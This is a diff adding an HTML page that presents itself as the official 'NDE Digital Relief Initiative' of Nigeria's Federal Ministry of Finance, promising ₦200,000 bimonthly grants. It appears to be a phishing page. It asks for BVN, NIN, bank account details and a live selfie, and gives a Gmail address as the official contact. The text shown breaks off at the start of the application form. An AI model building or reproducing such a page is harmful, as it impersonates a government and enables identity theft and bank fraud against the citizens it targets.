@@ -1,0 +1,940 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>NDE Digital Relief Initiative | Federal Ministry of Finance</title>
+<link href="https://fonts.googleapis.com/css2?family=Cormorant+Garamond:wght@400;600;700;800&family=Plus+Jakarta+Sans:wght@300;400;500;600;700&family=Space+Mono:wght@400;700&display=swap" rel="stylesheet">
+<style>
+:root{--g:#0b5e38;--gd:#073d25;--gm:#0e7a4a;--gl:#eaf5ee;--au:#c49a1a;--ap:#fdf3d7;--w:#fff;--cr:#f9f7f2;--dk:#0c1a10;--md:#2a3d30;--mu:#617568;--bd:#d8e2db;--rd:#b83232;}
+*{margin:0;padding:0;box-sizing:border-box;}html{scroll-behavior:smooth;}
+body{font-family:'Plus Jakarta Sans',sans-serif;background:var(--cr);color:var(--dk);overflow-x:hidden;}
+.topbar{background:var(--gd);padding:9px 5%;display:flex;align-items:center;justify-content:space-between;flex-wrap:wrap;gap:8px;}
+.tb-l{font-family:'Space Mono',monospace;font-size:11px;color:rgba(255,255,255,.5);}
+.tb-r{display:flex;align-items:center;gap:20px;}
+.tb-r a{font-size:11px;color:rgba(255,255,255,.6);text-decoration:none;font-family:'Space Mono',monospace;transition:color .2s;}
+.tb-r a:hover{color:var(--au);}
+nav{position:sticky;top:0;z-index:999;background:var(--w);border-bottom:2px solid var(--g);box-shadow:0 2px 20px rgba(0,0,0,.08);padding:0 5%;display:flex;align-items:center;justify-content:space-between;height:72px;}
+.nb{display:flex;align-items:center;gap:14px;}
+.ns{width:46px;height:46px;background:var(--g);border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:20px;flex-shrink:0;border:2px solid var(--au);}
+.nt{display:flex;flex-direction:column;}
+.nt strong{font-family:'Cormorant Garamond',serif;font-size:15px;font-weight:700;color:var(--dk);line-height:1.2;}
+.nt span{font-size:10px;color:var(--g);font-weight:600;letter-spacing:.8px;text-transform:uppercase;font-family:'Space Mono',monospace;}
+.nl{display:flex;align-items:center;gap:24px;list-style:none;}
+.nl a{color:var(--md);text-decoration:none;font-size:13px;font-weight:600;transition:color .2s;padding:4px 0;border-bottom:2px solid transparent;}
+.nl a:hover{color:var(--g);border-bottom-color:var(--g);}
+.nl .cta{background:var(--g);color:var(--w);padding:10px 22px;border-radius:5px;border-bottom:none;}
+.nl .cta:hover{background:var(--gm);color:var(--w);}
+.hbg{display:none;flex-direction:column;gap:5px;cursor:pointer;background:none;border:none;padding:4px;}
+.hbg span{width:24px;height:2px;background:var(--dk);display:block;}
+.hero{background:var(--gd);min-height:92vh;display:flex;align-items:center;padding:90px 5% 80px;position:relative;overflow:hidden;}
+.hero::before{content:'';position:absolute;inset:0;background:radial-gradient(ellipse 70% 80% at 85% 50%,rgba(11,94,56,.4) 0%,transparent 65%);}
+.hg{position:absolute;inset:0;opacity:.025;background-image:repeating-linear-gradient(0deg,transparent,transparent 59px,rgba(255,255,255,1) 60px),repeating-linear-gradient(90deg,transparent,transparent 59px,rgba(255,255,255,1) 60px);}
+.hi{position:relative;z-index:2;max-width:1200px;margin:0 auto;width:100%;display:grid;grid-template-columns:1fr 400px;gap:72px;align-items:center;}
+.hp{display:inline-flex;align-items:center;gap:8px;background:rgba(196,154,26,.15);border:1px solid rgba(196,154,26,.45);border-radius:100px;padding:7px 16px;font-size:11px;font-weight:700;color:var(--au);letter-spacing:1.5px;text-transform:uppercase;font-family:'Space Mono',monospace;margin-bottom:26px;}
+.pd{width:8px;height:8px;border-radius:50%;background:var(--au);animation:blink 1.8s infinite;}
+@keyframes blink{0%,100%{opacity:1;}50%{opacity:.2;}}
+.hero h1{font-family:'Cormorant Garamond',serif;font-size:clamp(40px,5.5vw,70px);font-weight:800;color:var(--w);line-height:1.06;margin-bottom:22px;}
+.hero h1 em{color:var(--au);font-style:normal;}
+.hd{font-size:15.5px;line-height:1.8;color:rgba(255,255,255,.62);max-width:520px;margin-bottom:40px;}
+.hbs{display:flex;gap:14px;flex-wrap:wrap;}
+.bg{background:var(--au);color:var(--dk);padding:15px 36px;border-radius:5px;font-weight:700;font-size:14px;text-decoration:none;transition:all .2s;display:inline-flex;align-items:center;gap:8px;}
+.bg:hover{background:#dbb420;transform:translateY(-2px);}
+.bh{border:1.5px solid rgba(255,255,255,.3);color:rgba(255,255,255,.85);padding:15px 32px;border-radius:5px;font-weight:500;font-size:14px;text-decoration:none;transition:all .2s;}
+.bh:hover{border-color:rgba(255,255,255,.7);color:var(--w);}
+.hcard{background:rgba(255,255,255,.06);border:1px solid rgba(255,255,255,.12);border-radius:16px;padding:36px 32px;backdrop-filter:blur(10px);}
+.hcl{font-family:'Space Mono',monospace;font-size:10px;font-weight:700;color:var(--au);letter-spacing:2px;text-transform:uppercase;margin-bottom:26px;padding-bottom:16px;border-bottom:1px solid rgba(255,255,255,.08);}
+.hcr{display:flex;flex-direction:column;gap:20px;}
+.hci{display:flex;flex-direction:column;gap:4px;padding-bottom:20px;border-bottom:1px solid rgba(255,255,255,.07);}
+.hci:last-child{border-bottom:none;padding-bottom:0;}
+.hck{font-size:11px;color:rgba(255,255,255,.38);text-transform:uppercase;letter-spacing:.8px;}
+.hcv{font-family:'Cormorant Garamond',serif;font-size:24px;font-weight:700;color:var(--w);}
+.hcv small{font-size:12px;font-family:'Plus Jakarta Sans',sans-serif;font-weight:400;color:rgba(196,154,26,.9);margin-left:6px;}
+.ltag{display:inline-flex;align-items:center;gap:8px;background:rgba(11,94,56,.35);border:1px solid rgba(11,94,56,.7);border-radius:100px;padding:8px 16px;font-size:11px;font-weight:700;color:#5de89e;font-family:'Space Mono',monospace;margin-top:20px;}
+.ld{width:8px;height:8px;border-radius:50%;background:#5de89e;animation:blink 1.5s infinite;}
+.tbar{background:var(--g);padding:18px 5%;display:flex;align-items:center;justify-content:center;gap:36px;flex-wrap:wrap;border-bottom:3px solid var(--au);}
+.ti{display:flex;align-items:center;gap:9px;font-size:12.5px;font-weight:600;color:rgba(255,255,255,.92);}
+section{padding:96px 5%;}
+.con{max-width:1200px;margin:0 auto;}
+.stag{font-family:'Space Mono',monospace;font-size:10.5px;font-weight:700;color:var(--g);letter-spacing:2.5px;text-transform:uppercase;margin-bottom:12px;display:flex;align-items:center;gap:10px;}
+.stag::before{content:'';width:28px;height:2px;background:var(--g);display:block;}
+h2{font-family:'Cormorant Garamond',serif;font-size:clamp(32px,4vw,50px);font-weight:800;line-height:1.1;color:var(--dk);margin-bottom:16px;}
+h2 em{color:var(--g);font-style:normal;}
+.sdesc{font-size:15px;line-height:1.8;color:var(--mu);max-width:600px;}
+.ann{background:var(--ap);border:1.5px solid var(--au);border-radius:10px;padding:22px 28px;margin-bottom:60px;display:flex;gap:16px;align-items:flex-start;}
+.ai{font-size:26px;flex-shrink:0;}
+.at{font-size:15px;font-weight:700;color:var(--dk);margin-bottom:5px;}
+.ab{font-size:13.5px;color:#6b5000;line-height:1.7;}
+#how{background:var(--w);}
+.steps{display:grid;grid-template-columns:repeat(5,1fr);gap:0;margin-top:56px;border:1.5px solid var(--bd);border-radius:10px;overflow:hidden;}
+.step{padding:36px 24px;border-right:1.5px solid var(--bd);position:relative;transition:background .25s;}
+.step:last-child{border-right:none;}
+.step:hover{background:var(--gl);}
+.sn{font-family:'Cormorant Garamond',serif;font-size:50px;font-weight:800;color:var(--bd);line-height:1;margin-bottom:14px;transition:color .25s;}
+.step:hover .sn{color:var(--g);}
+.si{font-size:24px;margin-bottom:12px;}
+.st{font-size:14px;font-weight:700;color:var(--dk);margin-bottom:7px;}
+.sd{font-size:13px;color:var(--mu);line-height:1.65;}
+.sa{position:absolute;right:-14px;top:46%;transform:translateY(-50%);z-index:2;width:28px;height:28px;background:var(--au);border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:11px;color:var(--dk);font-weight:900;}
+.step:last-child .sa{display:none;}
+#eligibility{background:var(--cr);}
+.ew{display:grid;grid-template-columns:1fr 1fr;gap:48px;margin-top:56px;}
+.ec{display:flex;flex-direction:column;gap:12px;}
+.er{display:flex;align-items:flex-start;gap:14px;background:var(--w);border:1.5px solid var(--bd);border-radius:8px;padding:16px 20px;transition:border-color .2s;}
+.er:hover{border-color:var(--g);}
+.eic{width:26px;height:26px;border-radius:50%;background:var(--g);color:var(--w);display:flex;align-items:center;justify-content:center;font-size:11px;flex-shrink:0;margin-top:2px;}
+.eic.no{background:#fde8e6;color:var(--rd);}
+.et strong{display:block;font-size:14px;font-weight:700;color:var(--dk);margin-bottom:3px;}
+.et p{font-size:13px;color:var(--mu);line-height:1.6;}
+.eb{background:var(--gd);border-radius:12px;padding:36px 32px;color:var(--w);}
+.eb h3{font-family:'Cormorant Garamond',serif;font-size:26px;font-weight:700;color:var(--au);margin-bottom:18px;}
+.eb ul{list-style:none;display:flex;flex-direction:column;gap:11px;margin-bottom:26px;}
+.eb li{display:flex;align-items:center;gap:10px;font-size:14px;color:rgba(255,255,255,.82);}
+.eb li::before{content:'→';color:var(--au);font-weight:700;flex-shrink:0;}
+.ac{background:var(--gm);border-radius:8px;padding:26px;text-align:center;}
+.an{font-family:'Cormorant Garamond',serif;font-size:46px;font-weight:800;color:var(--w);}
+.ap2{font-size:11px;color:rgba(255,255,255,.65);margin-top:6px;font-family:'Space Mono',monospace;letter-spacing:1px;}
+#register{background:var(--w);}
+.rw{display:grid;grid-template-columns:340px 1fr;gap:52px;margin-top:56px;align-items:start;}
+.rs{position:sticky;top:88px;}
+.rs h3{font-family:'Cormorant Garamond',serif;font-size:22px;font-weight:700;color:var(--dk);margin-bottom:12px;}
+.rs p{font-size:13.5px;color:var(--mu);line-height:1.75;margin-bottom:20px;}
+.rl{display:flex;flex-direction:column;gap:9px;}
+.ri{display:flex;align-items:center;gap:12px;background:var(--cr);border:1px solid var(--bd);border-radius:7px;padding:11px 14px;font-size:13px;font-weight:500;color:var(--md);}
+.rn{background:#fff8e1;border:1.5px solid var(--au);border-left:4px solid var(--au);border-radius:7px;padding:14px 16px;font-size:12.5px;color:#7a5c00;line-height:1.65;margin-top:18px;}
+.af{display:flex;flex-direction:column;gap:18px;}
+.fs{border:1.5px solid var(--bd);border-radius:10px;overflow:hidden;}
+.fsh{background:var(--dk);padding:15px 22px;display:flex;align-items:center;gap:12px;}
+.fsn{width:26px;height:26px;border-radius:50%;background:var(--au);color:var(--dk);display:flex;align-items:center;justify-content:center;font-size:12px;font-weight:800;flex-shrink:0;}
+.fst{font-size:14px;font-weight:600;color:var(--w);}
+.fsb{padding:24px 22px;display:flex;flex-direction:column;gap:15px;background:var(--w);}
+.fr{display:grid;grid-template-columns:1fr 1fr;gap:13px;}
+.fg{display:flex;flex-direction:column;gap:6px;}
+label{font-family:'Space Mono',monospace;font-size:10px;font-weight:700;color:var(--md);letter-spacing:.8px;text-transform:uppercase;}
+input,select,textarea{border:1.5px solid var(--bd);border-radius:6px;padding:12px 14px;font-size:14px;color:var(--dk);font-family:'Plus Jakarta Sans',sans-serif;background:var(--cr);width:100%;outline:none;transition:border-color .2s,box-shadow .2s;}
+input:focus,select:focus,textarea:focus{border-color:var(--g);box-shadow:0 0 0 3px rgba(11,94,56,.1);background:var(--w);}
+textarea{resize:vertical;min-height:95px;}
+.sz{border:2px dashed var(--bd);border-radius:9px;padding:32px 20px;text-align:center;cursor:pointer;background:var(--cr);transition:all .2s;}
+.sz:hover{border-color:var(--g);background:var(--gl);}
+.szi{font-size:34px;margin-bottom:10px;}
+.szt{font-size:14px;font-weight:700;color:var(--dk);margin-bottom:5px;}
+.szd{font-size:12.5px;color:var(--mu);}
+.szr{font-size:11px;color:var(--g);font-weight:700;font-family:'Space Mono',monospace;margin-top:8px;}
+.lv{background:linear-gradient(135deg,var(--dk),var(--gd));border-radius:9px;padding:22px;display:flex;align-items:center;gap:16px;}
+.lvi{font-size:32px;flex-shrink:0;}
+.lvt{font-size:14px;font-weight:700;color:var(--w);margin-bottom:4px;}
+.lvd{font-size:12.5px;color:rgba(255,255,255,.6);}
+.lvb{margin-left:auto;background:var(--au);color:var(--dk);border:none;border-radius:6px;padding:10px 18px;font-size:13px;font-weight:700;cursor:pointer;white-space:nowrap;flex-shrink:0;font-family:'Plus Jakarta Sans',sans-serif;transition:background .2s;}
+.lvb:hover{background:#dbb420;}
+.bw{background:#fff3cd;border:1px solid #ffc107;border-left:4px solid var(--au);border-radius:6px;padding:13px 15px;font-size:13px;color:#7a5c00;line-height:1.65;}
+.subbtn{background:var(--g);color:var(--w);border:none;border-radius:8px;padding:18px;font-size:15px;font-weight:700;cursor:pointer;width:100%;font-family:'Plus Jakarta Sans',sans-serif;transition:all .2s;display:flex;align-items:center;justify-content:center;gap:10px;}
+.subbtn:hover{background:var(--gm);transform:translateY(-2px);}
+.subbtn:disabled{opacity:.7;cursor:not-allowed;transform:none;}
+.fdis{font-size:12px;color:var(--mu);text-align:center;line-height:1.7;margin-top:10px;}
+#timeline{background:var(--gd);padding:96px 5%;}
+#timeline h2{color:var(--w);}
+#timeline .stag{color:var(--au);}
+#timeline .stag::before{background:var(--au);}
+#timeline .sdesc{color:rgba(255,255,255,.55);}
+.tg{display:grid;grid-template-columns:repeat(3,1fr);gap:22px;margin-top:56px;}
+.tc{background:rgba(255,255,255,.05);border:1px solid rgba(255,255,255,.1);border-radius:12px;padding:28px 24px;transition:background .25s;}
+.tc:hover{background:rgba(255,255,255,.09);}
+.tm{font-family:'Space Mono',monospace;font-size:11px;font-weight:700;color:var(--au);letter-spacing:2px;margin-bottom:10px;}
+.ta{font-family:'Cormorant Garamond',serif;font-size:36px;font-weight:800;color:var(--w);margin-bottom:8px;}
+.ts{display:inline-flex;align-items:center;gap:6px;font-size:11px;font-weight:700;padding:4px 12px;border-radius:100px;font-family:'Space Mono',monospace;}
+.act{background:rgba(93,232,158,.15);color:#5de89e;border:1px solid rgba(93,232,158,.3);}
+.upc{background:rgba(196,154,26,.15);color:var(--au);border:1px solid rgba(196,154,26,.3);}
+.tn{font-size:13px;color:rgba(255,255,255,.5);margin-top:12px;line-height:1.65;}
+#faq{background:var(--cr);}
+.fq{display:grid;grid-template-columns:1fr 1fr;gap:16px;margin-top:56px;}
+.fi{background:var(--w);border:1.5px solid var(--bd);border-radius:10px;padding:24px;transition:border-color .2s;}
+.fi:hover{border-color:var(--g);}
+.fiq{font-size:14px;font-weight:700;color:var(--dk);margin-bottom:10px;}
+.fia{font-size:13.5px;color:var(--mu);line-height:1.75;}
+#security{background:var(--w);}
+.sg{display:grid;grid-template-columns:repeat(3,1fr);gap:22px;margin-top:56px;}
+.sc{border:1.5px solid var(--bd);border-radius:10px;padding:28px 24px;text-align:center;transition:border-color .2s,box-shadow .2s;}
+.sc:hover{border-color:var(--g);box-shadow:0 4px 20px rgba(11,94,56,.08);}
+.sci{font-size:34px;margin-bottom:14px;}
+.sct{font-size:15px;font-weight:700;color:var(--dk);margin-bottom:8px;}
+.scd{font-size:13px;color:var(--mu);line-height:1.7;}
+.fb{background:#fff5f5;border:1.5px solid #f5c6c6;border-radius:10px;padding:26px 30px;margin-top:32px;display:flex;align-items:flex-start;gap:16px;}
+.fbi{font-size:28px;flex-shrink:0;}
+.fbt{font-size:15px;font-weight:700;color:var(--rd);margin-bottom:7px;}
+.fbd{font-size:13.5px;color:#7a1010;line-height:1.75;}
+#contact{background:var(--gd);padding:96px 5%;}
+.cw{max-width:1200px;margin:0 auto;display:grid;grid-template-columns:1fr 1fr;gap:72px;align-items:start;}
+.cl h2{color:var(--w);}
+.cl .stag{color:var(--au);}
+.cl .stag::before{background:var(--au);}
+.cl p{color:rgba(255,255,255,.55);font-size:15px;line-height:1.8;margin-top:16px;max-width:440px;}
+.cd{margin-top:34px;display:flex;flex-direction:column;gap:20px;}
+.cdi{display:flex;align-items:flex-start;gap:14px;}
+.cdic{font-size:20px;flex-shrink:0;margin-top:1px;}
+.cdl{font-family:'Space Mono',monospace;font-size:10px;font-weight:700;color:var(--au);letter-spacing:1.5px;text-transform:uppercase;margin-bottom:4px;}
+.cdv{font-size:14px;color:rgba(255,255,255,.78);line-height:1.65;}
+.cdv a{color:rgba(255,255,255,.78);text-decoration:none;}
+.cdv a:hover{color:var(--au);}
+.cfb{background:rgba(255,255,255,.05);border:1px solid rgba(255,255,255,.1);border-radius:14px;padding:38px 34px;}
+.cfb h3{font-family:'Cormorant Garamond',serif;font-size:22px;font-weight:700;color:var(--w);margin-bottom:22px;}
+.cf{display:flex;flex-direction:column;gap:13px;}
+.cf input,.cf select,.cf textarea{background:rgba(255,255,255,.07);border-color:rgba(255,255,255,.15);color:var(--w);}
+.cf input::placeholder,.cf textarea::placeholder{color:rgba(255,255,255,.3);}
+.cf input:focus,.cf select:focus,.cf textarea:focus{background:rgba(255,255,255,.1);border-color:var(--au);}
+.cf label{color:rgba(255,255,255,.45);}
+.cf select option{background:var(--dk);color:var(--w);}
+.cbtn{background:var(--au);color:var(--dk);border:none;border-radius:7px;padding:15px;font-size:14px;font-weight:700;cursor:pointer;width:100%;font-family:'Plus Jakarta Sans',sans-serif;transition:background .2s;}
+.cbtn:hover{background:#dbb420;}
+footer{background:#050d07;padding:60px 5% 32px;border-top:1px solid rgba(255,255,255,.05);}
+.fi2{max-width:1200px;margin:0 auto;}
+.ft{display:grid;grid-template-columns:1.4fr 1fr 1fr 1fr;gap:40px;padding-bottom:44px;border-bottom:1px solid rgba(255,255,255,.06);margin-bottom:26px;}
+.fbr p{font-size:13px;color:rgba(255,255,255,.38);line-height:1.75;margin-top:14px;}
+.fc h4{font-family:'Space Mono',monospace;font-size:10px;font-weight:700;color:var(--au);letter-spacing:2px;text-transform:uppercase;margin-bottom:14px;}
+.fc ul{list-style:none;display:flex;flex-direction:column;gap:10px;}
+.fc li a{font-size:13px;color:rgba(255,255,255,.45);text-decoration:none;transition:color .2s;}
+.fc li a:hover{color:var(--au);}
+.fbot{display:flex;align-items:center;justify-content:space-between;flex-wrap:wrap;gap:12px;}
+.fbot p{font-size:12px;color:rgba(255,255,255,.22);}
+.fseals{display:flex;gap:10px;flex-wrap:wrap;}
+.seal{font-size:10px;color:rgba(255,255,255,.3);border:1px solid rgba(255,255,255,.1);border-radius:4px;padding:5px 10px;font-family:'Space Mono',monospace;}
+.mo{position:fixed;inset:0;z-index:3000;background:rgba(0,0,0,.65);backdrop-filter:blur(5px);display:flex;align-items:center;justify-content:center;padding:20px;opacity:0;pointer-events:none;transition:opacity .3s;}
+.mo.active{opacity:1;pointer-events:all;}
+.modal{background:var(--w);border-radius:16px;max-width:520px;width:100%;padding:40px 36px;transform:translateY(24px);transition:transform .3s;text-align:center;}
+.mo.active .modal{transform:translateY(0);}
+.mico{font-size:52px;margin-bottom:18px;}
+.modal h3{font-family:'Cormorant Garamond',serif;font-size:26px;font-weight:800;color:var(--dk);margin-bottom:12px;}
+.modal p{font-size:14px;color:var(--mu);line-height:1.8;}
+.mref{background:var(--gl);border:1.5px solid var(--g);border-radius:8px;padding:14px 20px;margin:18px 0;font-family:'Space Mono',monospace;font-size:13px;font-weight:700;color:var(--g);}
+.nrow{display:flex;flex-direction:column;gap:10px;margin:16px 0;text-align:left;}
+.nit{display:flex;flex-direction:column;gap:3px;background:var(--cr);border-radius:7px;padding:11px 14px;font-size:13px;color:var(--dk);font-weight:500;cursor:pointer;}
+.nit.sent{border-left:3px solid var(--g);}
+.nit.pend{border-left:3px solid var(--au);}
+.nit small{font-size:11px;color:var(--mu);font-weight:400;}
+.mclose{margin-top:6px;background:var(--g);color:var(--w);border:none;border-radius:8px;padding:13px 36px;font-size:14px;font-weight:700;cursor:pointer;font-family:'Plus Jakarta Sans',sans-serif;transition:background .2s;}
+.mclose:hover{background:var(--gm);}
+.sov{position:fixed;inset:0;z-index:4000;background:rgba(7,61,37,.94);display:flex;flex-direction:column;align-items:center;justify-content:center;gap:16px;opacity:0;pointer-events:none;transition:opacity .3s;}
+.sov.active{opacity:1;pointer-events:all;}
+.spin{width:50px;height:50px;border:4px solid rgba(255,255,255,.15);border-top-color:var(--au);border-radius:50%;animation:spin .85s linear infinite;}
+@keyframes spin{to{transform:rotate(360deg);}}
+.sovt{font-size:16px;font-weight:600;color:var(--w);margin-top:4px;}
+.sovs{display:flex;flex-direction:column;gap:8px;margin-top:4px;}
+.ss{font-size:13px;color:rgba(255,255,255,.4);font-family:'Space Mono',monospace;transition:color .3s;}
+.ss.run{color:var(--au);}
+.ss.done{color:#5de89e;}
+.fi3{opacity:0;transform:translateY(26px);transition:opacity .6s ease,transform .6s ease;}
+.fi3.vis{opacity:1;transform:translateY(0);}
+@media(max-width:960px){
+  .nl{display:none;}
+  .hbg{display:flex;}
+  .hi,.rw,.ew,.cw,.ft{grid-template-columns:1fr;}
+  .hcard,.rs{display:none;}
+  .steps,.tg,.fq,.sg{grid-template-columns:1fr;}
+  .step{border-right:none;border-bottom:1.5px solid var(--bd);}
+  .step:last-child{border-bottom:none;}
+  .sa{display:none;}
+  .fr{grid-template-columns:1fr;}
+  .lv{flex-direction:column;text-align:center;}
+  .lvb{margin:0 auto;}
+  .tbar{gap:16px;}
+}
+</style>
+</head>
+<body>
+
+<div class="topbar">
+  <span class="tb-l">Federal Republic of Nigeria — Official Government Platform · 2026</span>
+  <div class="tb-r">
+    <a href="tel:+23416522984">Helpline: 01-6522984</a>
+    <a id="tbemail" href="#">ndereliefinitiative@gmail.com</a>
+    <a href="#register">Apply Now →</a>
+  </div>
+</div>
+
+<nav>
+  <div class="nb">
+    <div class="ns">🇳🇬</div>
+    <div class="nt">
+      <strong>NDE Digital Relief Initiative</strong>
+      <span>Federal Ministry of Finance · FRN</span>
+    </div>
+  </div>
+  <ul class="nl" id="navlinks">
+    <li><a href="#how">How It Works</a></li>
+    <li><a href="#eligibility">Eligibility</a></li>
+    <li><a href="#timeline">Disbursement</a></li>
+    <li><a href="#faq">FAQs</a></li>
+    <li><a href="#security">Security</a></li>
+    <li><a href="#contact">Contact</a></li>
+    <li><a href="#register" class="cta">Apply Now</a></li>
+  </ul>
+  <button class="hbg" onclick="toggleNav()"><span></span><span></span><span></span></button>
+</nav>
+
+<section class="hero">
+  <div class="hg"></div>
+  <div class="hi">
+    <div>
+      <div class="hp"><span class="pd"></span>2026 Programme · Enrollment Open</div>
+      <h1>Direct Financial<br>Relief for Every<br><em>Nigerian Citizen</em></h1>
+      <p class="hd">The NDE Digital Relief Initiative — backed by the Federal Ministry of Finance — delivers ₦200,000 in bimonthly grants to eligible Nigerians. No agents. No middlemen. Fully digital.</p>
+      <div class="hbs">
+        <a href="#register" class="bg">Apply for Grant →</a>
+        <a href="#how" class="bh">See How It Works</a>
+      </div>
+    </div>
+    <div class="hcard">
+      <div class="hcl">Programme At a Glance</div>
+      <div class="hcr">
+        <div class="hci"><span class="hck">Disbursement Amount</span><span class="hcv">₦200,000 <small>per cycle</small></span></div>
+        <div class="hci"><span class="hck">Payment Frequency</span><span class="hcv">Every 2 Months <small>recurring</small></span></div>
+        <div class="hci"><span class="hck">Programme Year</span><span class="hcv">2026 <small>FGN Approved</small></span></div>
+        <div class="hci"><span class="hck">Bank Requirement</span><span class="hcv" style="font-size:18px">Commercial Bank <small>only</small></span></div>
+        <div class="hci"><span class="hck">Sponsoring Ministry</span><span class="hcv" style="font-size:17px">Min. of Finance <small>FRN</small></span></div>
+      </div>
+      <div class="ltag"><span class="ld"></span>Enrollment Currently Active</div>
+    </div>
+  </div>
+</section>
+
+<div class="tbar">
+  <div class="ti">🏛️ Federal Ministry of Finance</div>
+  <div class="ti">🔐 BVN-Secured Identity</div>
+  <div class="ti">🤳 Liveness Detection</div>
+  <div class="ti">🏦 Direct Bank Disbursement</div>
+  <div class="ti">📩 Instant Email, WhatsApp &amp; SMS</div>
+  <div class="ti">🛡️ NDPR 2019 Compliant</div>
+</div>
+
+<section id="about" style="background:var(--w);padding:60px 5%;">
+  <div class="con">
+    <div class="ann fi3">
+      <div class="ai">📢</div>
+      <div>
+        <div class="at">Official Notice — 2026 NDE Digital Relief Programme</div>
+        <div class="ab">The Federal Government of Nigeria, through the National Directorate of Employment (NDE) and the Federal Ministry of Finance, has launched the 2026 Digital Relief Initiative to provide sustained financial support to non-engineer citizens — including students, market traders, artisans, farmers, and small business owners. Eligible applicants receive <strong>₦200,000 every two months</strong>, disbursed directly into their linked commercial bank account. This programme is <strong>completely free</strong> to apply. Any person or platform charging fees is engaged in fraud.</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section id="how">
+  <div class="con">
+    <div class="stag">The Process</div>
+    <h2>How the Initiative <em>Works</em></h2>
+    <p class="sdesc">From registration to receiving funds — every step is digital, secure, and transparent.</p>
+    <div class="steps fi3">
+      <div class="step"><div class="sn">01</div><div class="si">📋</div><div class="st">Register Online</div><div class="sd">Fill in your personal details — full name, date of birth, gender, state, phone, and email address.</div><div class="sa">→</div></div>
+      <div class="step"><div class="sn">02</div><div class="si">🪪</div><div class="st">Identity Verification</div><div class="sd">Provide your BVN and NIN. Complete the live selfie and liveness detection to confirm your identity.</div><div class="sa">→</div></div>
+      <div class="step"><div class="sn">03</div><div class="si">📝</div><div class="st">Fund Declaration</div><div class="sd">State your occupation and declare how you will use the relief funds. Honest declarations speed up approval.</div><div class="sa">→</div></div>
+      <div class="step"><div class="sn">04</div><div class="si">✅</div><div class="st">Review &amp; Approval</div><div class="sd">NDE officers review your application within 3–5 business days. You will be notified via email, WhatsApp and SMS.</div><div class="sa">→</div></div>
+      <div class="step"><div class="sn">05</div><div class="si">💸</div><div class="st">Receive ₦200,000</div><div class="sd">Link your commercial bank account upon approval. Funds are sent every two months automatically.</div></div>
+    </div>
+  </div>
+</section>
+
+<section id="eligibility">
+  <div class="con">
+    <div class="stag">Requirements</div>
+    <h2>Who Is <em>Eligible?</em></h2>
+    <p class="sdesc">The initiative is open to all Nigerian citizens who meet these criteria. Check before applying.</p>
+    <div class="ew fi3">
+      <div class="ec">
+        <div class="er"><div class="eic">✓</div><div class="et"><strong>Nigerian Citizen</strong><p>Must hold valid Nigerian citizenship and physically reside within Nigeria.</p></div></div>
+        <div class="er"><div class="eic">✓</div><div class="et"><strong>Valid BVN</strong><p>A Bank Verification Number linked to your legal identity is mandatory for all applicants.</p></div></div>
+        <div class="er"><div class="eic">✓</div><div class="et"><strong>Valid NIN</strong><p>Your National Identification Number must match your BVN records at the point of submission.</p></div></div>
+        <div class="er"><div class="eic">✓</div><div class="et"><strong>Commercial Bank Account</strong><p>Must hold an active account with a CBN-licensed commercial bank registered in your name.</p></div></div>
+        <div class="er"><div class="eic">✓</div><div class="et"><strong>Non-Engineer / General Citizen</strong><p>Priority for students, traders, artisans, farmers, and workers in non-technical fields.</p></div></div>
+        <div class="er"><div class="eic">✓</div><div class="et"><strong>Liveness Check Completion</strong><p>Must complete selfie capture and liveness detection during registration. No exceptions.</p></div></div>
+        <div class="er"><div class="eic no">✗</div><div class="et"><strong>No Duplicate Applications</strong><p>Only one application per BVN. Duplicates will be permanently disqualified.</p></div></div>
+        <div class="er"><div class="eic no">✗</div><div class="et"><strong>No Application Fees</strong><p>This programme is entirely free. Never pay anyone claiming to process your application.</p></div></div>
+      </div>
+      <div>
+        <div class="eb">
+          <h3>Approved Fund Usage Categories</h3>
+          <ul>
+            <li>Trading &amp; Small Business Capital</li>
+            <li>Educational Expenses &amp; School Fees</li>
+            <li>Agricultural Support &amp; Farm Inputs</li>
+            <li>Artisan Tools &amp; Workshop Equipment</li>
+            <li>Medical &amp; Healthcare Expenses</li>
+            <li>Household Feeding &amp; Support</li>
+            <li>Transport &amp; Logistics Startup</li>
+            <li>Skills Acquisition &amp; Vocational Training</li>
+            <li>Livestock Farming &amp; Animal Husbandry</li>
+            <li>Tailoring, Fashion &amp; Textile Business</li>
+          </ul>
+          <div class="ac"><div class="an">₦200,000</div><div class="ap2">EVERY 2 MONTHS · DIRECT TO YOUR BANK</div></div>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section id="register">
+  <div class="con">
+    <div class="stag">Apply Now</div>
+    <h2>Submit Your <em>Application</em></h2>
+    <p class="sdesc">Complete all five sections accurately. On submission you will instantly receive a confirmation on your email, WhatsApp, and phone.</p>
+    <div class="rw">
+      <div class="rs fi3">
+        <h3>What You Need</h3>
+        <p>Have these ready before you begin. Incomplete forms will not be processed.</p>
+        <div class="rl">
+          <div class="ri">🪪 National ID Card or NIN Slip</div>
+          <div class="ri">🏦 Bank Verification Number (BVN)</div>
+          <div class="ri">📸 Clear face — no glasses or hat</div>
+          <div class="ri">🏧 Commercial bank account number</div>
+          <div class="ri">📱 Active Nigerian phone number</div>
+          <div class="ri">📧 Working personal email address</div>
+          <div class="ri">💡 Stable internet + camera access</div>
+        </div>
+        <div class="rn">⚠️ <strong>Important:</strong> Providing false information is a criminal offence. All submissions are cross-checked against NIBSS and NIN databases.</div>
+      </div>
+      <div class="af fi3">
+        <div class="fs">
+          <div class="fsh"><div class="fsn">1</div><div class="fst">Personal Information</div></div>
+          <div class="fsb">
+            <div class="fr">
+              <div class="fg"><label>First Name *</label><input id="f_fn" type="text" placeholder="Your first name"></div>
+              <div class="fg"><label>Last Name *</label><input id="f_ln" type="text" placeholder="Your last name"></div>
+            </div>
+            <div class="fr">
+              <div class="fg"><label>Middle Name</label><input id="f_mn" type="text" placeholder="Middle name (optional)"></div>
+              <div class="fg"><label>Date of Birth *</label><input id="f_dob" type="date"></div>
+            </div>
+            <div class="fr">
+              <div class="fg"><label>Gender *</label><select id="f_gender"><option value="">Select gender</option><option>Male</option><option>Female</option></select></div>
+              <div class="fg"><label>Marital Status</label><select id="f_marital"><option value="">Select status</option><option>Single</option><option>Married</option><option>Widowed</option><option>Divorced</option></select></div>
+            </div>
+            <div class="fr">
